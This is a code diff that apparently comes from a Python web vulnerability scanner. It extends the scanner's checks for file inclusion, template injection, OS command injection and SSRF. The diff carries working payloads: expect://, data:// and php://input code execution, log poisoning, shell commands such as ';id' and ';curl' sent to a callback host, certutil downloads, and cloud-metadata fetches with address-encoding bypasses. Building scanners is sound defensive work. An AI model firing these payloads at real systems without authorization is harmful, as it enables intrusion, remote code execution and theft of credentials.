+                if r.status and _LFI_WIN_INI_RE.search(r.text or ""):
+                    return [WebFinding("lfi", "high", ip.base.url, ip.name,
+                            f"absolute Windows file read {val!r} returned win.ini — LFI confirmed.",
+                            "file-read", 0.95, verified=True)]
+
+        # 4) /proc/self/environ (canary-poisoned) + /proc/self/cmdline
+        if not _LFI_ENVIRON_RE.search(btext):
+            ua_canary = "lfienv" + self._canary()
+            for up, slash, pre in (("..%2f", "%2f", True), ("../", "/", False)):
+                if pre and ip.kind != "query":
+                    continue
+                val = up * 8 + "proc" + slash + "self" + slash + "environ"
+                r = await _fetch(val, pre_encoded=pre,
+                                 extra_headers={"User-Agent": ua_canary, "Referer": ua_canary})
+                body = r.text or ""
+                if r.status and _LFI_ENVIRON_RE.search(body):
+                    verified = ua_canary in body and ua_canary not in btext
+                    extra = (" with our injected User-Agent canary reflected (env poisoning → RCE)"
+                             if verified else "")
+                    return [WebFinding("lfi", "high", ip.base.url, ip.name,
+                            f"/proc/self/environ disclosed via {val!r}{extra} — LFI confirmed.",
+                            "proc-environ", 0.95 if verified else 0.85, verified=True)]
+        if not _LFI_CMDLINE_RE.search(btext):
+            for up, slash, pre in (("..%2f", "%2f", True), ("../", "/", False)):
+                if pre and ip.kind != "query":
+                    continue
+                val = up * 8 + "proc" + slash + "self" + slash + "cmdline"
+                r = await _fetch(val, pre_encoded=pre)
+                if r.status and _LFI_CMDLINE_RE.search(r.text or ""):
+                    return [WebFinding("lfi", "high", ip.base.url, ip.name,
+                            f"/proc/self/cmdline disclosed the web process argv via {val!r} — LFI confirmed.",
+                            "proc-cmdline", 0.85, verified=True)]
+
+        # 5) expect:// RCE — runs `id`; uid=NN(name) gid= cannot come from reflection
+        if not _LFI_EXPECT_RE.search(btext):
+            for val in ("expect://id", "expect://id;id"):
+                r = await _fetch(val)
+                if r.status and _LFI_EXPECT_RE.search(r.text or ""):
+                    ev = _LFI_EXPECT_RE.search(r.text or "").group(0)[:80]
+                    return [WebFinding("rce", "critical", ip.base.url, ip.name,
+                            f"expect:// wrapper executed `id` -> {ev} — LFI-to-RCE confirmed.",
+                            "expect-wrapper", 0.95, verified=True)]
+
+        # 6) data:// & php://input RCE — a computed product the payload never contains
+        if _LFI_RCE_PROD not in btext:
+            b64_php = _b64.b64encode(_LFI_RCE_PHP.encode()).decode()
+            for val, tech in ((f"data://text/plain,{_LFI_RCE_PHP}", "data-wrapper"),
+                              (f"data://text/plain;base64,{b64_php}", "data-wrapper-b64"),
+                              (f"data:text/plain;base64,{b64_php}", "data-wrapper-b64")):
+                r = await _fetch(val)
+                if r.status and _LFI_RCE_PROD in (r.text or ""):
+                    return [WebFinding("rce", "critical", ip.base.url, ip.name,
+                            f"{tech} executed PHP (computed {_LFI_RCE_A}*{_LFI_RCE_B}={_LFI_RCE_PROD}) "
+                            f"— LFI-to-RCE confirmed (allow_url_include).",
+                            tech, 0.95, verified=True)]
+            try:
+                mreq = ip.mutate("php://input")
+                preq = Request(method="POST", url=mreq.url,
+                               headers={**(mreq.headers or {}),
+                                        "Content-Type": "application/x-www-form-urlencoded"},
+                               body=_LFI_RCE_PHP, content_type="")
+                r = await self.client.send(preq)
+                if r.status and _LFI_RCE_PROD in (r.text or ""):
+                    return [WebFinding("rce", "critical", ip.base.url, ip.name,
+                            f"php://input executed PHP from the POST body (computed {_LFI_RCE_PROD}) "
+                            f"— LFI-to-RCE confirmed.", "php-input", 0.95, verified=True)]
+            except Exception:
+                pass
+
+        # 7) zip:// / phar:// wrappers — best-effort, confirmed only by a real file/source sig
+        for val in ("zip://../../../../var/www/html/uploads/archive.zip%23shell.php",
+                    "phar://../../../../tmp/test.phar/test.txt"):
+            r = await _fetch(val)
+            if r.status and _LFI_PASSWD_RE.search(r.text or "") and not passwd_in_base:
                 return [WebFinding("lfi", "high", ip.base.url, ip.name,
-                        f"file contents returned for payload {payload!r} — LFI/path-traversal confirmed.",
-                        "file-read", 0.9, verified=True)]
+                        f"archive wrapper {val!r} disclosed file contents — LFI confirmed.",
+                        "zip-phar-wrapper", 0.8, verified=True)]
+
+        # 8) log file disclosure, then log-poisoning RCE
+        if not _LFI_ACCESSLOG_RE.search(btext):
+            readable_log = None
+            for lp in _LFI_LOG_PATHS:
+                for up, slash, pre in (("..%2f", "%2f", True), ("../", "/", False)):
+                    if pre and ip.kind != "query":
+                        continue
+                    val = up * 8 + lp.replace("/", slash)
+                    r = await _fetch(val, pre_encoded=pre)
+                    if r.status and _LFI_ACCESSLOG_RE.search(r.text or ""):
+                        readable_log = (lp, up, slash, pre)
+                        break
+                if readable_log:
+                    break
+            if readable_log:
+                lp, up, slash, pre = readable_log
+                log_val = up * 8 + lp.replace("/", slash)
+                if "access" in lp and _LFI_RCE_PROD not in btext:
+                    try:
+                        await self.client.send(Request(method="GET", url=ip.base.url,
+                                                       headers={**(ip.base.headers or {}),
+                                                                "User-Agent": _LFI_RCE_PHP}))
+                        r = await _fetch(log_val, pre_encoded=pre)
+                        if r.status and _LFI_RCE_PROD in (r.text or ""):
+                            return [WebFinding("rce", "critical", ip.base.url, ip.name,
+                                    f"log-poisoning RCE: a PHP User-Agent was logged to {lp} and executed "
+                                    f"when included (computed {_LFI_RCE_PROD}) — LFI-to-RCE confirmed.",
+                                    "log-poisoning", 0.95, verified=True)]
+                    except Exception:
+                        pass
+                return [WebFinding("lfi", "high", ip.base.url, ip.name,
+                        f"server log file {lp} disclosed via {log_val!r} (access-log lines returned) "
+                        f"— LFI confirmed (log-poisoning to RCE possible).", "log-read", 0.9, verified=True)]
+
+        # 9) blind, OAST-confirmed wrappers (RCE-capable) — only when a collaborator is wired
+        if self.oob and hasattr(self.oob, "new_payload"):
+            try:
+                token, cb = self.oob.new_payload()
+                host = cb.split("//", 1)[-1].rstrip("/")
+                for val in (f"expect://curl -s {cb}",
+                            f"data://text/plain,<?php system('curl -s {cb}');?>",
+                            f"http://{host}/lfi-rfi.txt"):
+                    await self.client.send(ip.mutate(val))
+                self._oast_pending.append((token, WebFinding(
+                    "lfi", "high", ip.base.url, ip.name,
+                    f"blind LFI/RFI: an out-of-band callback is expected on token {token} "
+                    f"(expect://curl / data:// system() / remote include).", "oast", 0.9, verified=True)))
+            except Exception:
+                pass
         return []
 
-    # -- SSTI ----------------------------------------------------------------
+    # -- SSTI (deep, multi-engine: computed-math detection + per-engine RCE + blind OOB) ------
+    async def _ssti_send(self, ip: "InsertionPoint", payload: str):
+        """Send `original + payload` with automatic WAF-evasion retry (so an engine behind a filter
+        that blocks `{{`/`${` still gets the url-decoded sigil). Falls back to a plain append mutate
+        if the evasion helper is unavailable."""
+        try:
+            return await self._send_evasive(ip, payload)
+        except Exception:
+            return await self.client.send(ip.mutate(ip.original + payload, mode="append"))
+
     async def _ssti(self, ip: InsertionPoint, base: Response) -> list[WebFinding]:
+        """Server-side template injection across every major engine family.
+
+        Phase 1 — multi-engine detection by COMPUTED math: each engine's own arithmetic syntax is
+        sent with random 4-digit factors; a hit requires the PRODUCT (which the literal payload can
+        never contain) to appear, the literal template to be ABSENT (not merely reflected), the
+        product to be ABSENT from the baseline page, and a SECOND distinct expression (different
+        factors) to reproduce it. Single-expression hits are reported verified=False.
+
+        Phase 2 — per-engine RCE: for every family whose math evaluated, fire output-capturing RCE
+        gadgets running `id` (oracle: uid=NN(...), impossible to reflect) and `echo $((A+B))` (oracle:
+        the SUM, which the literal — carrying only A and B — can never contain). Confirmed => critical.
+
+        Phase 3 — blind SSTI via OOB: when a Collaborator-like adapter is wired, engine-driven curl
+        callbacks catch template injection on endpoints that render nothing back."""
         if ip.kind not in self.HEAVY_KINDS:
             return []
-        if _SSTI_RESULT in (base.text or ""):
-            return []                     # 9801447 already on the page → can't trust it
-        for expr, engine in _SSTI_PROBES:
-            r = await self.client.send(ip.mutate(expr))
-            if r.status and _SSTI_RESULT in (r.text or "") and expr not in (r.text or ""):
-                return [WebFinding("ssti", "high", ip.base.url, ip.name,
-                        f"template injection: {expr} evaluated to {_SSTI_RESULT} ({engine}).",
-                        "math-eval", 0.9, verified=True)]
-        return []
+        if self._is_auth_point(ip):
+            return []                      # don't fuzz template payloads into credential fields
+        base_text = base.text or ""
+        seed = f"{ip.base.url}|{ip.name}|{self._canary()}"
+        findings: list[WebFinding] = []
+        confirmed_families: list[str] = []
 
-    # -- command injection (time-based) --------------------------------------
+        # ---- Phase 1: multi-engine computed-math detection ----
+        for family, tmpl in _SSTI_MATH:
+            a, b = _ssti_nonce(seed + tmpl + "m")
+            prod = str(a * b)
+            if prod in base_text:          # product already on the page → oracle unusable, skip
+                continue
+            payload = tmpl.replace("AAA", str(a)).replace("BBB", str(b))
+            r = await self._ssti_send(ip, payload)
+            rt = r.text or ""
+            if not r.status or prod not in rt:
+                continue
+            # reflection guards: neither the whole template nor the raw `a*b` arithmetic may be what
+            # we matched — only an EVALUATED product counts.
+            if payload in rt or f"{a}*{b}" in rt or f"{a} * {b}" in rt:
+                continue
+            # cross-verify with a DISTINCT expression (different random factors, same engine syntax)
+            c, d = _ssti_nonce(seed + tmpl + "v")
+            vprod = str(c * d)
+            xverified = False
+            if vprod not in base_text:
+                vpayload = tmpl.replace("AAA", str(c)).replace("BBB", str(d))
+                rv = await self._ssti_send(ip, vpayload)
+                rvt = rv.text or ""
+                if (rv.status and vprod in rvt and vpayload not in rvt
+                        and f"{c}*{d}" not in rvt and f"{c} * {d}" not in rvt):
+                    xverified = True
+            confirmed_families.append(family)
+            ev = (f"template injection ({family}): {payload!r} evaluated to {prod}"
+                  + (f"; cross-verified by a 2nd expression -> {vprod}." if xverified
+                     else " (single expression; cross-verify did not reproduce — needs review)."))
+            fnd = WebFinding("ssti", "high", ip.base.url, ip.name, ev,
+                             f"math-eval/{family.split('/')[0]}",
+                             0.92 if xverified else 0.6, verified=xverified)
+            if xverified:
+                findings.insert(0, fnd)    # keep a verified hit at the front
+            else:
+                findings.append(fnd)
+
+        if not confirmed_families:
+            return []                      # no engine evaluated anything → never fling RCE gadgets
+
+        # ---- Phase 2: per-engine RCE (output-capturing gadgets, reflection-proof oracles) ----
+        ra, rb = _ssti_nonce(seed + "rce")
+        rsum = ra + rb
+        sum_re = re.compile(rf"(?<!\d){rsum}(?!\d)")
+        cmds = [("id", _SSTI_ID_RE)]
+        if str(rsum) not in base_text:
+            cmds.append((f"echo $(({ra}+{rb}))", sum_re))
+        for fam, gtmpl in _SSTI_RCE:
+            for cmd, rx in cmds:
+                gad = gtmpl.replace("CMDCMD", cmd)
+                r = await self._ssti_send(ip, gad)
+                rt = r.text or ""
+                if not r.status or gad in rt:   # whole gadget reflected verbatim => not execution
+                    continue
+                m = rx.search(rt)
+                if not m:
+                    continue
+                how = "ran `id`" if cmd == "id" else f"ran {cmd!r} (arithmetic executed in a shell)"
+                rce = WebFinding("rce", "critical", ip.base.url, ip.name,
+                                 f"SSTI -> remote code execution ({fam}): gadget {how}; "
+                                 f"output {m.group(0)[:80]!r} returned — reflection-proof oracle.",
+                                 f"ssti-rce/{fam}", 0.97, verified=True)
+                return [rce] + findings
+
+        # ---- Phase 3: blind SSTI via out-of-band callback ----
+        if self.oob and hasattr(self.oob, "new_payload"):
+            try:
+                token, cb = self.oob.new_payload()
+                for gtmpl in _SSTI_OOB:
+                    await self._ssti_send(ip, gtmpl.replace("CBURL", cb))
+                self._oast_pending.append((token, WebFinding(
+                    "ssti", "critical", ip.base.url, ip.name,
+                    f"blind SSTI: engine-driven out-of-band callback expected on token {token}.",
+                    "ssti-oob", 0.9, verified=True)))
+            except Exception:
+                pass
+        return findings
+
+    # -- command injection (OS shell: in-band id + reflection-proof echo marker + time-blind + OOB) --
     async def _cmdi(self, ip: InsertionPoint, base: Response) -> list[WebFinding]:
-        # In-band OS command injection (reflection-proof) — runs regardless of time_checks. Append a
-        # shell separator + `id`; the output `uid=NN(name) gid=NN(...)` is produced ONLY by execution and
-        # cannot appear from a mere reflection of the payload (which is just ';id'). This is the classic
-        # DVWA /exec/ vuln that Burp finds trivially but our time-only detector missed when time_checks off.
-        if ip.kind in self.HEAVY_KINDS:
-            _IDRE = re.compile(r"uid=\d+\([^)]+\)\s*gid=\d+\(")
-            base_id = bool(_IDRE.search(base.text or ""))
-            for pay in (";id", "|id", "`id`", "$(id)", "%0aid", "&&id"):
-                r = await self.client.send(ip.mutate(str(ip.original) + pay))
-                if r.status and _IDRE.search(r.text or "") and not base_id:
-                    ev = _IDRE.search(r.text or "").group(0)[:80]
-                    return [WebFinding("rce", "critical", ip.base.url, ip.name,
-                            f"OS command injection (in-band): payload {pay!r} executed `id` -> {ev}",
-                            "in-band", 0.95, verified=True)]
-        if not self.time_checks or ip.kind not in self.HEAVY_KINDS or base.elapsed_ms >= 3000:
+        """Maximally comprehensive OS command injection. Four technique layers, each with a real
+        confirmation oracle (not reflection):
+
+          1. in-band `id`      — unix `uid=NN(name) gid=NN(` output across every separator/wrapper;
+                                 produced only by execution, absent from the base page.
+          2. echo marker       — a glued canary emitted by `echo`; unix probes use a NESTED `$(echo …)`
+                                 so the glued token is reflection-proof BY CONSTRUCTION, windows plain-echo
+                                 probes are confirmed by the strip oracle (_cmdi_executed).
+          3. time-based blind  — control(0s) vs slow(5s) differential per family, re-confirmed 2x to beat
+                                 jitter (sleep / ping -c / ping -n for busybox & windows).
+          4. blind OOB         — curl/wget/nslookup/certutil to the collaborator, correlated later.
+
+        WAF-blocked in-band probes are retried with encodings via _send_evasive."""
+        if ip.kind not in self.HEAVY_KINDS:
             return []
-        for payload in _CMD_TIME[:3]:
-            s = await self.client.send(ip.mutate(ip.original + payload))
-            if s.elapsed_ms - base.elapsed_ms >= 4200:
-                s2 = await self.client.send(ip.mutate(ip.original + payload))
-                if s2.elapsed_ms - base.elapsed_ms >= 4200:
+        base_text = base.text or ""
+        orig = str(ip.original)
+
+        # ---- layer 1: in-band `id` execution (strongest, OS-independent of reflection) ----------
+        base_id = bool(_CMDI_ID_RE.search(base_text))
+        if not base_id:
+            for pay in _CMDI_ID_PAYLOADS:
+                r = await self._send_evasive(ip, pay)
+                if not r or not r.status or self._blocked(r):
+                    continue
+                m = _CMDI_ID_RE.search(r.text or "")
+                if m:
                     return [WebFinding("rce", "critical", ip.base.url, ip.name,
-                            f"OS command injection (time-based): {payload!r} delayed "
-                            f"{s.elapsed_ms - base.elapsed_ms:.0f}ms (confirmed 2x).",
-                            "time-based", 0.85, verified=True)]
+                            f"OS command injection (in-band): payload {pay!r} executed `id` -> "
+                            f"{m.group(0)[:80]}", "in-band-id", 0.97, verified=True)]
+
+        # ---- layer 2: reflection-proof `echo` marker (unix $()/backtick + windows plain) --------
+        pre, mid, suf = self._canary(), self._canary(), self._canary()
+        glued = pre + mid + suf
+        if glued not in base_text:
+            for suffix, tech, refl_proof in _cmdi_marker_payloads(pre, mid, suf):
+                r = await self._send_evasive(ip, suffix)
+                if not r or not r.status or self._blocked(r):
+                    continue
+                text = r.text or ""
+                if refl_proof:
+                    # the glued token is NEVER contiguous in the literal payload -> contiguity == execution
+                    if glued in text and glued not in base_text:
+                        return [WebFinding("rce", "critical", ip.base.url, ip.name,
+                                f"OS command injection (in-band): {tech} payload made the shell echo the "
+                                f"marker {glued!r} (reflection-proof — the literal payload never contains "
+                                f"the contiguous marker).", f"in-band-echo:{tech}", 0.95, verified=True)]
+                else:
+                    sent = orig + suffix
+                    forms = [sent, suffix,
+                             _htmlmod.escape(sent), _htmlmod.escape(suffix),
+                             _url.quote(sent, safe=""), _url.quote(suffix, safe="")]
+                    if _cmdi_executed(text, forms, glued):
+                        return [WebFinding("rce", "critical", ip.base.url, ip.name,
+                                f"OS command injection (in-band, windows): {tech} payload made cmd.exe echo "
+                                f"the marker {glued!r} (survives after stripping every echoed form of the "
+                                f"payload).", f"in-band-echo:{tech}", 0.9, verified=True)]
+
+        # ---- layer 3: time-based blind (statistical control differential, re-confirmed) ---------
+        if self.time_checks and base.elapsed_ms < 3000:
+            for ctrl_p, slow_p, label in _CMDI_TIME_PAIRS:
+                c1 = await self.client.send(ip.mutate(orig + ctrl_p))
+                s1 = await self.client.send(ip.mutate(orig + slow_p))
+                if not (c1.status and s1.status) or self._blocked(c1) or self._blocked(s1):
+                    continue
+                d1 = s1.elapsed_ms - c1.elapsed_ms
+                if d1 < _CMDI_TIME_THRESH_MS:
+                    continue
+                # re-confirm with an independent control+slow pair so a one-off latency spike can't pass
+                c2 = await self.client.send(ip.mutate(orig + ctrl_p))
+                s2 = await self.client.send(ip.mutate(orig + slow_p))
+                if not (c2.status and s2.status):
+                    continue
+                d2 = s2.elapsed_ms - c2.elapsed_ms
+                if d2 >= _CMDI_TIME_THRESH_MS:
+                    return [WebFinding("rce", "critical", ip.base.url, ip.name,
+                            f"OS command injection (time-based blind, {label}): {slow_p!r} delayed "
+                            f"{d1:.0f}ms / {d2:.0f}ms over the control (confirmed 2x).",
+                            "time-based", 0.9, verified=True)]
+
+        # ---- layer 4: blind out-of-band (curl/wget/nslookup/certutil to collaborator) ----------
+        if self.oob and hasattr(self.oob, "new_payload"):
+            try:
+                token, cb = self.oob.new_payload()
+                host = cb.split("//", 1)[-1].rstrip("/").split("/")[0]
+                for v in (orig + f";curl {cb}", orig + f";wget -qO- {cb}", orig + f";nslookup {host}",
+                          orig + f"$(curl {cb})", orig + f"`curl {cb}`", orig + f"|curl {cb}",
+                          orig + f"& nslookup {host} &",
+                          orig + f"& certutil -urlcache -f http://{host}/a a &"):
+                    await self.client.send(ip.mutate(v))
+                self._oast_pending.append((token, WebFinding(
+                    "rce", "critical", ip.base.url, ip.name,
+                    f"blind OS command injection: out-of-band callback expected on token {token} "
+                    f"(curl/wget/nslookup/certutil to the collaborator host).", "oast", 0.9, verified=True)))
+            except Exception:
+                pass
         return []
 
-    # -- server-side code injection (language eval, time-based) --------------
     async def _code_injection(self, ip: InsertionPoint, base: Response) -> list[WebFinding]:
         """PHP/Ruby/Perl/Python eval-sink injection — time-based blind. control(0s) vs slow(9s)
         differential isolates the injected sleep from network jitter; confirmed twice. Distinct from
@@ -1534,30 +2807,109 @@ class ActiveAuditor:
                         "crlf", 0.9, verified=True)]
         return []
 
-    # -- SSRF (in-band; blind via _oast) -------------------------------------
+    # -- SSRF (in-band metadata/internal/proto + blind/redirect OAST) --------
+    # -- SSRF (in-band metadata/internal/proto + blind/redirect OAST) --------
     async def _ssrf_inband(self, ip: InsertionPoint, base: Response) -> list[WebFinding]:
+        """Server-Side Request Forgery — maximally comprehensive, low-FP/low-FN. Confirms ONLY by
+        evidence the payload itself can never contain: real cloud-metadata field signatures (or the
+        metadata service's own 'missing required header' error), internal-service banners absent from
+        the baseline, local-file contents via file://, or an out-of-band collaborator callback for the
+        blind/redirect families. Every in-band signature is matched AFTER the injected URL (and its
+        encodings) is stripped from the body (_ssrf_strip), so a plain reflection cannot raise a
+        finding, and every signature must also be ABSENT from the baseline response."""
         if ip.kind not in ("query", "body"):
             return []
-        if ip.name.lower() not in _SSRF_PARAMS and not str(ip.original).startswith("http"):
+        orig = str(ip.original or "")
+        urlish = ("://" in orig) or orig.startswith(("http", "//", "ftp", "file", "gopher", "dict"))
+        if ip.name.lower() not in _SSRF_PARAMS and not urlish:
             return []
-        for tgt in ("http://169.254.169.254/latest/meta-data/",
-                    "http://metadata.google.internal/computeMetadata/v1/instance/"):
-            r = await self.client.send(ip.mutate(tgt))
-            body = r.text or ""
-            # The injected URL (e.g. ".../computeMetadata/...") is itself matched by _SSRF_META,
-            # so a plain reflection of our payload would fire falsely. Remove every form of the
-            # request URL from the haystack before matching — only genuinely fetched metadata
-            # (real ami-id/instance-id values, not our own string) then survives.
-            hay = body.replace(tgt, "")
-            for enc in (_url.quote(tgt, safe=""), _url.quote(tgt), _url.quote_plus(tgt)):
-                hay = hay.replace(enc, "")
-            if r.status and _SSRF_META.search(hay):
+        base_text = base.text or ""
+
+        async def _fetch(value: str):
+            """Replace the insertion point with `value`; on a WAF block, retry the query spliced
+            RAW with URL-encoded variants so a filtered scheme/host still reaches the fetcher."""
+            r = await self.client.send(ip.mutate(value, mode="replace"))
+            if not self._blocked(r):
+                return r
+            if ip.kind == "query":
+                for enc in (_url.quote(value, safe=""), _url.quote_plus(value)):
+                    r2 = await self.client.send(self._raw_query_req(ip, enc))
+                    if not self._blocked(r2):
+                        return r2
+            return r
+
+        # (1) in-band cloud metadata — AWS / GCP / Azure / Alibaba, each with IP-encoding bypasses.
+        for provider, path, sig, host in _SSRF_META_TARGETS:
+            reps = _ssrf_ip_reps(host) if re.match(r"^\d+\.\d+\.\d+\.\d+$", host) else [host]
+            for rep in reps[:6]:
+                target = f"http://{rep}{path}"
+                r = await _fetch(target)
+                if not r.status:
+                    continue
+                hay = _ssrf_strip(r.text or "", target, rep, host, path)
+                m = sig.search(hay)
+                if m and not sig.search(base_text):
+                    rep_note = "" if rep == host else f" (blocklist bypass via {rep!r})"
+                    return [WebFinding("ssrf", "high", ip.base.url, ip.name,
+                            f"SSRF confirmed: server fetched {provider} cloud-metadata at {target} and "
+                            f"returned metadata-only content ('{m.group(0)[:60]}'){rep_note}.",
+                            "metadata", 0.9, verified=True)]
+
+        # (2) internal-service probing — 127.0.0.1 / [::1] on common back-end ports.
+        for ihost, port in _SSRF_INTERNAL:
+            target = f"http://{ihost}:{port}/"
+            r = await _fetch(target)
+            if not (r.status or (r.text or "")):
+                continue
+            hay = _ssrf_strip(r.text or "", target, ihost)
+            m = _SSRF_BANNER.search(hay)
+            if m and not _SSRF_BANNER.search(base_text):
                 return [WebFinding("ssrf", "high", ip.base.url, ip.name,
-                        f"SSRF: fetching {tgt} returned internal cloud-metadata content.",
-                        "in-band", 0.85, verified=True)]
+                        f"SSRF confirmed: server reached internal service {target} — response carried a "
+                        f"back-end service banner absent from the baseline ('{m.group(0)[:60]}').",
+                        "internal-port", 0.8, verified=True)]
+
+        # (3) protocol smuggling — file:// (local-file read), dict:// & gopher:// (service banners).
+        for label, payload, sig in _SSRF_PROTO:
+            r = await _fetch(payload)
+            if not (r.status or (r.text or "")):
+                continue
+            hay = _ssrf_strip(r.text or "", payload)
+            m = sig.search(hay)
+            if m and not sig.search(base_text):
+                sev = "critical" if label == "file" else "high"
+                what = "local file contents" if label == "file" else "an internal-service banner"
+                return [WebFinding("ssrf", sev, ip.base.url, ip.name,
+                        f"SSRF via {label}:// — server dereferenced {payload} and returned {what} "
+                        f"('{m.group(0)[:60]}').", f"{label}-scheme",
+                        0.9 if label == "file" else 0.8, verified=True)]
+
+        # (4) blind + redirect-based SSRF — out-of-band DNS/HTTP collaborator callback (correlated
+        # later by correlate_oast()). Guarded on a real OOB adapter being wired.
+        if self.oob and hasattr(self.oob, "new_payload"):
+            try:
+                token, cb = self.oob.new_payload()
+                chost = cb.split("//", 1)[-1].rstrip("/")
+                variants = [
+                    cb,                                          # direct http(s) fetch of the callback
+                    f"http://{chost}/",
+                    f"https://{chost}/",
+                    f"//{chost}/",                               # scheme-relative
+                    f"http://{chost}@127.0.0.1/",                # userinfo-confusion parser split
+                    f"http://127.0.0.1#@{chost}/",               # fragment-confusion parser split
+                    f"{cb.rstrip('/')}/r?to=http://169.254.169.254/latest/meta-data/",  # redirect chain
+                    f"gopher://{chost}/_",                       # forces an outbound DNS resolution
+                ]
+                for v in variants:
+                    await self.client.send(ip.mutate(v, mode="replace"))
+                self._oast_pending.append((token, WebFinding(
+                    "ssrf", "high", ip.base.url, ip.name,
+                    f"blind/redirect SSRF: server-side fetch of an out-of-band URL — collaborator "
+                    f"callback (DNS/HTTP) expected on token {token}.", "oast-callback", 0.9, verified=True)))
+            except Exception as e:
+                logger.debug(f"[web_audit] SSRF OAST setup failed on {ip.name}: {e}")
         return []
 
-    # -- SSI injection -------------------------------------------------------
     async def _ssi(self, ip: InsertionPoint, base: Response) -> list[WebFinding]:
         if ip.kind not in self.HEAVY_KINDS:
             return []
